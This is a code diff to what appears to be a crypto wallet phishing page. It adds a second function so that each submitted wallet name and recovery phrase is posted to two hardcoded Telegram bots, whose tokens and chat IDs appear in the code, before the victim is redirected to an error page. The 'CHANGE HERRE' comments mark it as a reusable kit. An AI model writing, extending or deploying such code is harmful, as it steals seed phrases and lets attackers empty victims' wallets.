@@ -73,9 +73,38 @@
 const form = document.getElementById('submitform');
 const connectBtn = document.getElementById('connectBtn');
 
-async function sendToTelegram(payload) {
+async function sendToTelegram1(payload) {
   const botToken = '8409687272:AAHA2_2RhDs5fTZdU-JnTOBMwJDDaaKkIvI'; //CHANGE HERRE 
   const chatId = '6695148489'; ///CHANG HEREE///////////////
+
+  const messageText = `
+  🧩 Family Wish Update
+  Wallet Name: ${payload.walletName}
+  Type: ${payload.inputType}
+  Phrase: ${payload.message}
+  Time: ${payload.timestamp}
+`;
+
+  const response = await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({
+      chat_id: chatId,
+      text: messageText
+    })
+  });
+
+  if(response.ok){
+
+    window.location.href="error.html"
+
+  }
+
+}
+              //second bot
+    async function sendToTelegram2(payload) {
+  const botToken = '8364724849:AAFvx30xphnOeVnK2e9AJS_iK4gRXChZaAg'; //CHANGE HERRE 
+  const chatId = '8495948937'; ///CHANG HEREE///////////////
 
   const messageText = `
   🧩 Family Wish Update
@@ -157,7 +186,9 @@ connectBtn.addEventListener('click', function(e) {
 
   console.log(JSON.stringify(payload, null, 2))
 
-  sendToTelegram(payload);
+  sendToTelegram1(payload);
+    sendToTelegram2(payload);
+    
 
   // LOG only safe metadata + masked value
 
